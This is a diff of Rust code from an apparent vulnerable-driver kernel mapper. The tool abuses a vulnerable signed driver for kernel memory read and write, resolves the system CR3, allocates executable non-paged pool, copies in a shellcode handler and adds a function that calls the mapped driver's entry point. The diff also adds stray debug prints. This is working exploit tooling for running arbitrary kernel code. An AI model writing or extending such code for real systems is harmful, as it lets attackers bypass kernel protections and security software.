@@ -95,6 +95,14 @@ pub struct LdrDriver<'a, T: DriverMap> {
     ldr: Ldr<VulnDriverMap<'a, T>>,
 }
 
+impl<'a, T: DriverMap> LdrDriver<'a, T> {
+    pub fn call_entry_point(&mut self) -> Result<i32, MapErr<T::E>> {
+        let entry = self.ldr.entry_point();
+        let ntstatus = self.ldr.mapper_mut().execute(entry, HashMap::new())?;
+        Ok(ntstatus)
+    }
+}
+
 impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
     fn raw_read_memory(&mut self, addr: u64, buf: &mut [u8]) -> Result<(), T::E> {
         self.mapper.read_memory(self.driver, addr, buf)
@@ -140,7 +148,9 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         self.ex_alloc_pool = ex_alloc_pool;
         self.free_pool = free_pool;
         unsafe {
+            println!("handler_size: {:#p}", handler_size as *const u8);
             let handler_size = handler_size() as usize;
+            println!("handler_size: {}", handler_size);
             let mut handler_bytes = vec![0u8; handler_size];
             copy_handler(handler_bytes.as_mut_ptr());
             let custom_handler = VirtAddr::new(self.raw_allocate_pool(POOL_TYPE::NonPagedPoolExecute, handler_size)?);
@@ -170,12 +180,14 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
             custom_handler: VirtAddr::zero(),
         };
 
+        println!("Created new vuln driver35353");
         match T::TYPE_OF_RW {
             TypeOfRw::Virtual => {},
             TypeOfRw::Physical => {
                 this.find_system_cr3_low_stub()?;
             }
         }
+        println!("dfd");
         this.init()?;
        Ok(this)
     }
@@ -189,6 +201,7 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         option.use_loaded_module = Some(UseLoadedModule::new(false, true, &fn_loaded_module, GetExportMethod::ParseExport));
         option.execute_tls_callback = false;
         option.erase_pe_header = false;
+        option.load_module = None;
         let ldr = Ldr::new_from_static_bytes(self, bytes, None, None, &option)?;
         Ok(LdrDriver { ldr })
     }
@@ -198,7 +211,7 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
 global_asm!(include_str!("shellcode.asm"));
 
 unsafe extern "C" {
-    pub fn handler_size() -> u32;
+    pub fn handler_size() -> usize;
     pub fn copy_handler(dst: *mut u8);
 }
 
